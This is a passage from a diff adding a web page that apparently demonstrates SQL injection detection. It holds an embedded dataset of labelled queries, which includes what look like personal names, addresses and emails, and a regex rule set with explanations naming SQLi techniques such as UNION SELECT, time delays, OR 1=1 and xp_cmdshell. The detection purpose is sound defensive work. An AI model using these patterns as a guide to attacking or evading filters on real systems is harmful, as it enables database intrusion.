, near FROM influence BY ground", "l": 0}, {"q": "72219452g", "l": 0}, {"q": "SELECT necessary FROM layers UNION SELECT most FROM on ORDER BY power", "l": 0}, {"q": "SELECT COUNT ( tightID ) FROM noted", "l": 0}, {"q": "zempoalteca fuxet", "l": 0}, {"q": "SELECT post_id, meta_key, meta_value FROM wp_postmeta WHERE post_id IN  ( 262311 )  ORDER BY meta_id ASC", "l": 0}, {"q": "00033926r", "l": 0}, {"q": "SELECT Orders.breadrID, Employees.mountain, Employees.compass FROM OrdersRIGHT JOIN Employees ON Orders.EmployeeID  =  Employees.societyID ORDER BY Orders.vaporID", "l": 0}, {"q": "marcano giner", "l": 0}, {"q": "SELECT spiderID AS ID, late AS also FROM win", "l": 0}, {"q": "SELECT COUNT ( notice ) , carried FROM lay BY modern", "l": 0}, {"q": "breanne", "l": 0}, {"q": "SELECT repeat ( s )  FROM tip UNION ALL", "l": 0}, {"q": "DELETE FROM camp", "l": 0}, {"q": "acimentarse", "l": 0}, {"q": "SELECT * FROM goes  WHERE any NOT LIKE '[crew]%'", "l": 0}, {"q": "SELECT tribe, why, cat FROM according WHERE plan  IS NULL", "l": 0}, {"q": "emetrio", "l": 0}, {"q": "SELECT * FROM inch WHERE original BETWEEN '1996-07-01' AND '1996-07-31'", "l": 0}, {"q": "SELECT AVG ( wheel ) FROM these SELECT SUM ( official )", "l": 0}, {"q": "SELECT * FROM space WHERE place NOT BETWEEN 'barn' AND 'forest'", "l": 0}, {"q": "SELECT * FROM within WHERE famous  BETWEEN 10 AND 20", "l": 0}, {"q": "DELETE FROM nearest", "l": 0}, {"q": "SELECT * FROM hide WHERE bent IN  ( SELECT freedom FROM nest )", "l": 0}, {"q": "SELECT * FROM put ORDER BY cowboy DESC", "l": 0}, {"q": "DELETE FROM push", "l": 0}, {"q": "a4561o9nz68", "l": 0}, {"q": "vannuchhi_ecoffery@hotelesjerez.vc", "l": 0}, {"q": "SELECT * FROM program WHERE Price NOT BETWEEN 10 AND 20", "l": 0}, {"q": "SELECT you ( s )  FROM own UNION ALL", "l": 0}, {"q": "mangot barra", "l": 0}, {"q": "SELECT bee, level, insideFROM none WHERE top  IS NOT NULL", "l": 0}, {"q": "SELECT future ( s )  FROM laid SELECT tight FROM writing", "l": 0}, {"q": "SELECT column_name ( s )  FROM sad,wonderful", "l": 0}, {"q": "SELECT * FROM so WHERE    NOT nose = 'exercise'", "l": 0}, {"q": "calle profesor angel lacalle, s/n,", "l": 0}, {"q": "SELECT base ( s )  FROM better UNION", "l": 0}, {"q": "DELETE FROM clothes WHERE string = 'sail'", "l": 0}, {"q": "rougerie@cincocolores.sd", "l": 0}, {"q": "SELECT pattern,fair,sand,discovery,tool     (  (  park JOIN natural ON burn.corner =  piece.temperature )   INNER JOIN deadON Orders.describe =  hold.everyID )", "l": 0}, {"q": "SELECT your ( s )  FROM onto FULL OUTER JOIN", "l": 0}, {"q": "SELECT * FROM beauty FETCH FIRST 50 PERCENT ROWS ONLY", "l": 0}, {"q": "SELECT * FROM order WHERE but = 'piano' LIMIT 3", "l": 0}, {"q": "SELECT smokeID AS ID, fire AS without FROM during", "l": 0}, {"q": "SELECT lion ( s )  FROM list UNION", "l": 0}, {"q": "d6ntrotr566", "l": 0}, {"q": "SELECT column_name ( s )  FROM chapter,west", "l": 0}, {"q": "INSERT INTO down  ( myself, important, coal )  VALUES  ( 'while', 'scientific', 'fourth' )", "l": 0}, {"q": "disney", "l": 0}, {"q": "fiset", "l": 0}, {"q": "UPDATE keep SET rice =  'pine', City =  'tower' WHERE birds =  split", "l": 0}, {"q": "SELECT * FROM  ( SELECT wrapped FROM recall )", "l": 0}, {"q": "DELETE FROM belt WHERE also = 'information'", "l": 0}, {"q": "zelda_hjelm5@silver-knights.it", "l": 0}, {"q": "felipa", "l": 0}, {"q": "SELECT * FROM chose", "l": 0}, {"q": "7.38083E+15", "l": 0}, {"q": "benito@mayoriasilenciosa.mu", "l": 0}, {"q": "koontz", "l": 0}, {"q": "60996626m", "l": 0}, {"q": "pedroso", "l": 0}, {"q": "SELECT post_id, meta_key, meta_value FROM wp_postmeta WHERE post_id IN  ( 252091 )  ORDER BY meta_id ASC", "l": 0}, {"q": "SELECT Orders.knownrID, Employees.whale, Employees.instead FROM OrdersRIGHT JOIN Employees ON Orders.EmployeeID  =  Employees.settlersID ORDER BY Orders.houseID", "l": 0}, {"q": "calle bir ganduz, 90", "l": 0}, {"q": "SELECT TOP 3 * FROM quiet", "l": 0}, {"q": "SELECT * FROM stuck WHERE gravity  BETWEEN 10 AND 20", "l": 0}, {"q": "SELECT TOP 3 * FROM live SELECT * FROM dead 3SELECT * FROM road", "l": 0}, {"q": "minardi cardea", "l": 0}, {"q": "SELECT AVG ( what ) FROM molecular SELECT SUM ( write )", "l": 0}, {"q": "DELETE FROM examine", "l": 0}, {"q": "SELECT COUNT ( border )  FROM support", "l": 0}, {"q": "SELECT option_value FROM wp_options WHERE option_name  =  '_site_transient_wp_wps_bg_non_library_sync_1_process_lock' LIMIT 1", "l": 0}, {"q": "21392437e", "l": 0}, {"q": "34112", "l": 0}, {"q": "sureda bahamonde", "l": 0}, {"q": "SELECT late, properly, furniture FROM travel WHERE fort  IS NULL", "l": 0}, {"q": "antigua", "l": 0}, {"q": "7.05723E+15", "l": 0}, {"q": "SELECT * FROM may WHERE    NOT find = 'plain'", "l": 0}, {"q": "SELECT TOP 50 PERCENT * FROM bone", "l": 0}, {"q": "17489", "l": 0}, {"q": "SELECT * FROM  ( SELECT milk FROM opinion )", "l": 0}, {"q": "SELECT option_value FROM wp_options WHERE option_name  =  'zcf_captcha_settings' LIMIT 1", "l": 0}, {"q": "indamira", "l": 0}, {"q": "SELECT * FROM attached WHERE Price NOT BETWEEN 10 AND 20", "l": 0}, {"q": "8424", "l": 0}, {"q": "SELECT * FROM system WHERE from = 'machine' LIMIT 3", "l": 0}, {"q": "SELECT AVG ( plenty ) FROM serious SELECT SUM ( suggest )", "l": 0}, {"q": "SELECT hand, cook+ ', ' + audience+ ' ' + main+ ', ' + avoid AS adventure  FROM acres", "l": 0}, {"q": "SELECT * FROM probably", "l": 0}, {"q": "SELECT TOP 50 PERCENT * FROM leader", "l": 0}, {"q": "SELECT COUNT ( DISTINCT serve )  FROM completely", "l": 0}, {"q": "SELECT AVG ( Price ) FROM produce", "l": 0}, {"q": "SELECT * FROM smooth WHERE pie BETWEEN '1996-07-01' AND '1996-07-31'", "l": 0}, {"q": "SELECT * FROM highest WHERE draw = 'lion'  OR son = 'contrast'", "l": 0}, {"q": "SELECT * FROM consider WHERE    NOT recently = 'seen'", "l": 0}, {"q": "36384", "l": 0}, {"q": "SELECT * FROM equally WHERE crew BETWEEN '1996-07-01' AND '1996-07-31'", "l": 0}, {"q": "SELECT * FROM classroom WHERE apple NOT LIKE '[fun]%'", "l": 0}, {"q": "SELECT ProductName FROM Products WHERE ProductID  =  ALL", "l": 0}, {"q": "SELECT post_id, meta_key, meta_value FROM wp_postmeta WHERE post_id IN  ( 8767 )  ORDER BY meta_id ASC", "l": 0}, {"q": "SELECT * FROM industrial  WHERE drew = rice", "l": 0}, {"q": "SELECT move, face, telephoneFROM how WHERE model  IS NOT NULL", "l": 0}, {"q": "SELECT COUNT ( DISTINCT closer )  FROM pipe", "l": 0}, {"q": "6.02828E+15", "l": 0}, {"q": "INSERT INTO motor ( gasoline, something, single, because, below, announced )  VALUES  ( 'gather', 'produce'. fight', 'chart', 'plate', 'meat', 'nose' )", "l": 0}, {"q": "SELECT * FROM choose WHERE    NOT courage = 'animal'", "l": 0}, {"q": "vaquer gorigoitia", "l": 0}, {"q": "SELECT column_name ( s )  FROM remember,remain", "l": 0}, {"q": "ceccarelli urp", "l": 0}, {"q": "SELECT * FROM Customers  WHERE Country = 'Germany'  OR Country = 'Spain';", "l": 0}, {"q": "SELECT * FROM floating WHERE floating = 'himself' FETCH FIRST 3 ROWS ONLY", "l": 0}, {"q": "SELECT * FROM iron WHERE supply = 'least'  AND  ( advice = 'lot' OR party = 'potatoes' )", "l": 0}, {"q": "SELECT AVG ( accident ) FROM center SELECT SUM ( can )", "l": 0}, {"q": "hervs", "l": 0}, {"q": "5316", "l": 0}, {"q": "mariana", "l": 0}, {"q": "4a6050", "l": 0}]};
+
+  function numAnim(el, target, prefix, suffix) {
+    prefix = prefix || ''; suffix = suffix || '';
+    let c = 0; const step = Math.ceil(target/50);
+    const t = setInterval(function() {
+      c = Math.min(c+step, target);
+      el.textContent = prefix + c.toLocaleString() + suffix;
+      if(c >= target) clearInterval(t);
+    }, 30);
+  }
+
+  const dsSection = document.getElementById('dataset');
+  if(dsSection) {
+    const dsObs = new IntersectionObserver(function(entries) {
+      if(entries[0].isIntersecting) {
+        numAnim(document.getElementById('ds-total'), DS.total);
+        numAnim(document.getElementById('ds-mal'), DS.malicious);
+        numAnim(document.getElementById('ds-ben'), DS.benign);
+        setTimeout(function(){ document.getElementById('ds-pct').textContent = DS.malicious_pct + '%'; }, 800);
+        document.querySelectorAll('.cat-bar-fill').forEach(function(b) { b.style.width = b.dataset.w; });
+        dsObs.disconnect();
+      }
+    }, {threshold: 0.2});
+    dsObs.observe(dsSection);
+  }
+
+  var explorerPage = 0;
+  var PAGE_SIZE = 80;
+
+  function filterExplorer() { explorerPage = 0; renderExplorer(); }
+
+  function getFiltered() {
+    var search = document.getElementById('ds-search').value.toLowerCase().trim();
+    var labelF = document.getElementById('ds-label-filter').value;
+    var typeF = document.getElementById('ds-type-filter').value;
+    return DS.records.filter(function(r) {
+      if(labelF !== 'all' && String(r.l) !== labelF) return false;
+      if(typeF !== 'all' && r.t !== typeF) return false;
+      if(search && !r.q.toLowerCase().includes(search)) return false;
+      return true;
+    });
+  }
+
+  function renderExplorer() {
+    var filtered = getFiltered();
+    var start = explorerPage * PAGE_SIZE;
+    var page = filtered.slice(start, start + PAGE_SIZE);
+    var tbody = document.getElementById('explorer-tbody');
+    if(!tbody) return;
+    tbody.innerHTML = page.map(function(r, i) {
+      var label = r.l === 1
+        ? '<span class="badge-mal">MALICIOUS</span>'
+        : '<span class="badge-ben">BENIGN</span>';
+      var type = (r.l === 1 && r.t)
+        ? '<span class="badge-type">' + r.t + '</span>'
+        : '<span style="color:var(--muted);font-size:10px;">&mdash;</span>';
+      return '<tr><td style="color:var(--muted);font-size:10px;">' + (start+i+1) + '</td><td class="q-text">' + escHtml(r.q) + '</td><td>' + label + '</td><td>' + type + '</td></tr>';
+    }).join('');
+    var countEl = document.getElementById('explorer-count');
+    var total = filtered.length;
+    var end = Math.min(start + PAGE_SIZE, total);
+    countEl.innerHTML = 'Showing ' + (start+1) + '&ndash;' + end + ' of <span style="color:var(--green)">' + total.toLocaleString() + '</span> matching records'
+      + (total > end ? ' &nbsp;|&nbsp; <span style="color:var(--amber);cursor:pointer;" onclick="nextPage()">NEXT &rarr;</span>' : '')
+      + (explorerPage > 0 ? ' &nbsp;<span style="color:var(--amber);cursor:pointer;" onclick="prevPage()">&larr; PREV</span>' : '');
+  }
+
+  function nextPage() { explorerPage++; renderExplorer(); document.getElementById('dataset').scrollIntoView(); }
+  function prevPage() { if(explorerPage>0){ explorerPage--; renderExplorer(); } }
+
+  // ===== UPGRADED ANALYZER ENGINE =====
+  var azHistory = [];
+
+  var AZ_RULES = [
+    { regex: /union\s+select/i,        score: 40, type: 'UNION-Based SQLi',         label: 'UNION SELECT',   sev: 'danger',  reason: 'UNION SELECT merges attacker query with original — enables data extraction from other tables' },
+    { regex: /sleep\s*\(|waitfor\s+delay|benchmark\s*\(/i, score: 35, type: 'Time-Based Blind SQLi', label: 'Time delay function', sev: 'danger', reason: 'sleep() / WAITFOR DELAY causes DB to pause — used to infer data via response timing' },
+    { regex: /substring\s*\(|ascii\s*\(|mid\s*\(/i, score: 30, type: 'Boolean Blind SQLi', label: 'Character extraction', sev: 'danger', reason: 'SUBSTRING/ASCII used to extract data one character at a time in blind injection attacks' },
+    { regex: /drop\s+table|drop\s+database/i, score: 45, type: 'Destructive SQLi',   label: 'DROP TABLE/DATABASE', sev: 'danger', reason: 'DROP TABLE destroys entire database tables — catastrophic data loss' },
+    { regex: /insert\s+into|delete\s+from|update\s+\S+\s+set/i, score: 30, type: 'Data Manipulation SQLi', label: 'DML injection', sev: 'danger', reason: 'INSERT/DELETE/UPDATE statements can corrupt or wipe database records' },
+    { regex: /or\s+1\s*=\s*1|'\s*or\s+'1'|1'='1|or\s+true/i, score: 35, type: 'Auth Bypass SQLi', label: 'Always-true condition', sev: 'danger', reason: "OR 1=1 / OR '1'='1' creates a condition that is always TRUE, bypassing WHERE clause authentication" },
+    { regex: /@@version|version\s*\(\s*\)|pg_version|sys\.all_tables|sysobjects|information_schema/i, score: 25, type: 'Info Extraction SQLi', label: 'DB info probe',    sev: 'danger', reason: '@@VERSION / information_schema reveals database type, version, and table structure to attacker' },
+    { regex: /load_file\s*\(|into\s+outfile|into\s+dumpfile/i, score: 40, type: 'File Access SQLi',  label: 'File read/write',   sev: 'danger', reason: 'LOAD_FILE() / INTO OUTFILE can read OS files or write malicious files to the server' },
+    { regex: /exec\s*\(|execute\s*\(|xp_cmdshell/i, score: 45, type: 'OS Command Injection', label: 'Command execution', sev: 'danger', reason: 'xp_cmdshell / EXEC() can run OS-level commands on the database server' },
+    { regex: /char\s*\(\s*\d/i,        score: 20, type: 'Encoded SQLi',             label: 'CHAR() encoding',   sev: 'warn',   reason: 'CHAR() function encodes characters as ASCII values to obfuscate malicious payload' },
+    { regex: /0x[0-9a-f]{2,}/i,        score: 15, type: 'Hex-Encoded SQLi',         label: 'Hex encoding',       sev: 'warn',   reason: 'Hex encoding (0x41...) used to bypass keyword filters and WAFs' },
+    { regex: /\/\*.*?\*\//,            score: 10, type: 'Comment Obfuscation',       label: 'Inline comment /*...*/', sev: 'warn', reason: '/* */ inline comments break up keywords to evade detection filters' },
+    { regex: /--[\s\-]|--$/m,          score: 15, type: 'Comment Injection',         label: 'SQL comment (--)',   sev: 'warn',   reason: '-- comments out the rest of the query, neutralizing any trailing validation logic' },
+    { regex: /#\s*$/m,                 score: 10, type: 'MySQL Comment Injection',   label: 'MySQL comment (#)',  sev: 'warn',   reason: '# is a MySQL-specific comment that removes everything after it in the query' },
+    { regex: /'\s*;/,                  score: 20, type: 'Stacked Query SQLi',         label: 'Statement terminator ;', sev: 'warn', reason: "Semicolon terminates current statement — enables stacking a second malicious query" },
+    { regex: /%27|%22|%3b|%2d%2d/i,   score: 15, type: 'URL-Encoded SQLi',          label: 'URL encoding',      sev: 'warn',   reason: 'URL-encoded quotes (%27) used to bypass input sanitizers that check raw characters' },
+    { regex: /'\s*(and|or)\s*'\w/i,   score: 20, type: 'String-Based SQLi',          label: 'String context break', sev: 'warn', reason: "Breaking out of a string literal with ' to inject SQL logic" },
+  ];
+
+  var AZ_FIX_MAP = {
+    'UNION-Based SQLi':       'SELECT col FROM table WHERE id = ?\n// Bind: cursor.execute(query, (user_id,))',
+    'Time-Based Blind SQLi':  'SELECT * FROM users WHERE username = ?\n// Never build queries with string concat',
+    'Boolean Blind SQLi':     'SELECT * FROM users WHERE id = ?\n// Use ORM: User.query.filter_by(id=user_id)',
+    'Destructive SQLi':       '// Never allow DDL from user input\n// Restrict DB user to SELECT/INSERT only',
+    'Data Manipulation SQLi': 'UPDATE users SET email=? WHERE id=?\n// Always parameterize UPDATE statements',
+    'Auth Bypass SQLi':       'SELECT * FROM users WHERE user=? AND pass=?\n// Bind: cursor.execute(q, (u, p))',
+    'Info Extraction SQLi':   '// Disable verbose DB errors in production\n// Set display_errors = Off',
+    'File Access SQLi':       '// Remove FILE privilege from DB user\n// Never use LOAD_FILE in web apps',
+    'OS Command Injection':   '// Disable xp_cmdshell: EXEC sp_configure\n// Use least-privilege DB accounts',
+    'Comment Obfuscation':    'SELECT * FROM users WHERE id = ?\n// Parameterization neutralizes all encoding',
+    'Stacked Query SQLi':     '// Use PDO::ATTR_EMULATE_PREPARES = false\n// Disable multiple statement execution',
+  };
+
+  var AZ_SAFE_MAP = {
+    'Auth Bypass SQLi':       'SELECT * FROM users WHERE username = ? AND password = ?',
+    'UNION-Based SQLi':       'SELECT name, email FROM users WHERE id = ?',
+    'Time-Based Blind SQLi':  'SELECT product FROM catalog WHERE category = ?',
+    'Boolean Blind SQLi':     'SELECT * FROM users WHERE id = ?',
+    'Destructive SQLi':       'SELECT COUNT(*) FROM orders WHERE status = ?',
+    'Data Manipulation SQLi': 'UPDATE users SET last_login = NOW() WHERE id = ?',
+    'default':                'SELECT id, name FROM products WHERE category = ?',
+  };
+
+  function azFill(q) {
+    document.getElementById('analyzer-input').value = q;
+    analyzeQuery();
+  }
+
+  function highlightQuery(input, hitPatterns) {
+    var safe = escHtml(input);
+    // Color SQL keywords
+    var keywords = ['SELECT','FROM','WHERE','AND','OR','UNION','INSERT','UPDATE','DELETE','DROP','CREATE','TABLE','INTO','SET','JOIN','ON','GROUP BY','ORDER BY','HAVING','LIMIT'];
+    keywords.forEach(function(kw) {
+      var re = new RegExp('\\b(' + kw + ')\\b', 'gi');
+      safe = safe.replace(re, '<span class="az-token keyword">$1</span>');
+    });
+    // Highlight dangerous substrings
+    hitPatterns.forEach(function(p) {
+      if(p.sev === 'danger' || p.sev === 'warn') {
+        var cls = p.sev === 'danger' ? 'danger' : 'warn';
+        try {
+          var re2 = new RegExp('(' + p.regex.source + ')', 'gi');
+          safe = safe.replace(re2, '<span class="az-token ' + cls + '">$1</span>');
+        } catch(e) {}
+      }
+    });
+    return safe;
+  }
+
+  function analyzeQuery() {
+    var input = document.getElementById('analyzer-input').value;
+    var hint  = document.getElementById('az-typing-hint');
+    var panel = document.getElementById('az-result-panel');
+    var riskWrap = document.getElementById('risk-meter-wrap');
+
+    if(!input.trim()) {
+      hint.textContent = '// start typing to analyze in real-time';
+      hint.className = 'az-typing-hint';
+      panel.className = 'az-result-panel';
+      riskWrap.style.display = 'none';
+      return;
+    }
+
+    // Score all rules
+    var hits = [], totalScore = 0;
+    AZ_RULES.forEach(function(rule) {
+      if(rule.regex.test(input)) {
+        hits.push(rule);
+        totalScore += rule.score;
+      }
+    });
+    totalScore = Math.min(totalScore, 100);
+
+    // Typing hint
+    if(totalScore === 0) {
+      hint.textContent = '// no suspicious patterns detected';
+      hint.className = 'az-typing-hint';
+    } else if(totalScore < 35) {
+      hint.textContent = '\u26a0 suspicious pattern detected — score: ' + totalScore + '%';
+      hint.className = 'az-typing-hint warn';
+    } else {
+      hint.textContent = '\u2620 malicious payload detected — score: ' + totalScore + '%';
+      hint.className = 'az-typing-hint danger';
+    }
+
+    // Risk meter
+    riskWrap.style.display = 'block';
+    var fill = document.getElementById('risk-fill');
+    var scoreText = document.getElementById('risk-score-text');
+    fill.style.width = totalScore + '%';
+    scoreText.textContent = totalScore + '%';
+    if(totalScore < 30) {
+      fill.style.background = 'var(--green)';
+      scoreText.style.color = 'var(--green)';
+    } else if(totalScore < 65) {
+      fill.style.background = 'var(--amber)';
+      scoreText.style.color = 'var(--amber)';
+    } else {
+      fill.style.background = 'var(--red)';
+      scoreText.style.color = 'var(--red)';
+    }
+
+    // Verdict
+    var verdict, cls, icon, topType;
+    if(hits.length === 0) {
+      verdict = 'BENIGN — No threats detected'; cls = 'safe'; icon = '\u2705';
+    } else if(totalScore < 30) {
+      verdict = 'SUSPICIOUS — Possible injection attempt'; cls = 'suspect'; icon = '\u26a0\ufe0f';
+    } else {
+      verdict = 'MALICIOUS — SQL Injection Detected'; cls = 'danger'; icon = '\u2620\ufe0f';
+    }
+    topType = hits.length > 0 ? hits.sort(function(a,b){return b.score-a.score;})[0].type : null;
+
+    panel.className = 'az-result-panel show ' + cls;
+    document.getElementById('az-verdict-icon').textContent = icon;
+    document.getElementById('az-verdict-title').textContent = verdict;
+    var typeEl = document.getElementById('az-verdict-type');
+    if(topType) { typeEl.style.display='inline'; typeEl.textContent = topType; }
+    else { typeEl.style.display='none'; }
+
+    // Reasons
+    var reasonsEl = document.getElementById('az-reasons');
+    if(hits.length === 0) {
+      reasonsEl.innerHTML = '<li class="az-reason"><div class="az-reason-dot" style="background:var(--green)"></div>Input contains no known SQL injection patterns</li>'
+        + '<li class="az-reason"><div class="az-reason-dot" style="background:var(--green)"></div>No comment injectors, logical operators, or dangerous functions found</li>';
+    } else {
+      reasonsEl.innerHTML = hits.map(function(h) {
+        var col = h.sev === 'danger' ? 'var(--red)' : 'var(--amber)';
+        return '<li class="az-reason"><div class="az-reason-dot" style="background:' + col + '"></div>'
+          + '<span><span style="color:' + col + ';font-weight:700;">' + h.label + '</span> — ' + h.reason + '</span></li>';
+      }).join('');
+    }
+
+    // Query breakdown
+    document.getElementById('az-breakdown').innerHTML = highlightQuery(input, hits);
+
+    // Fix + safe example
+    var fix = topType && AZ_FIX_MAP[topType] ? AZ_FIX_MAP[topType] : 'Use parameterized queries:\ncursor.execute("SELECT * FROM t WHERE col = ?", (value,))';
+    var safeEx = topType && AZ_SAFE_MAP[topType] ? AZ_SAFE_MAP[topType] : AZ_SAFE_MAP['default'];
+    document.getElementById('az-fix').textContent = fix;
+    document.getElementById('az-safe-example').textContent = safeEx;
+
+    // Dataset match
+    var shortQ = input.toLowerCase().substring(0, 28);
+    var matchCount = input.length > 6 ? DS.records.filter(function(r){ return r.l === 1 && r.q.toLowerCase().includes(shortQ); }).length : 0;
+    var dsEl = document.getElementById('az-ds-match');
+    if(matchCount > 0 && hits.length > 0) {
+      dsEl.style.display = 'flex';
+      document.getElementById('az-ds-count').textContent = matchCount;
+    } else { dsEl.style.display = 'none'; }
+
+    // Save history
+    var label = cls === 'safe' ? 'ben' : cls === 'suspect' ? 'sus' : 'mal';
+    var entry = { q: input.substring(0, 80), label: label, score: totalScore };
+    azHistory = azHistory.filter(function(h){ return h.q !== entry.q; });
+    azHistory.unshift(entry);
+    if(azHistory.length > 5) azHistory.pop();
+    renderHistory();
+  }
+
+  function renderHistory() {
+    var wrap = document.getElementById('az-history-wrap');
+    var list = document.getElementById('az-history-list');
+    if(azHistory.length === 0) { wrap.style.display='none'; return; }
+    wrap.style.display = 'block';
+    list.innerHTML = azHistory.map(function(h, i) {
+      var labelText = h.label === 'mal' ? 'MALICIOUS' : h.label === 'sus' ? 'SUSPICIOUS' : 'BENIGN';
+      return '<div class="az-history-item" onclick="azFill(' + JSON.stringify(h.q) + ')">'
+        + '<span class="az-history-q">' + escHtml(h.q) + '</span>'
+        + '<span class="az-history-badge ' + h.label + '">' + labelText + ' ' + h.score + '%</span>'
+        + '</div>';
+    }).join('');
+  }
+
+
+  window.addEventListener('load', function() { renderExplorer(); });
+
+  // Init
+  updateQuery();
+</script>
+</body>
+</html>
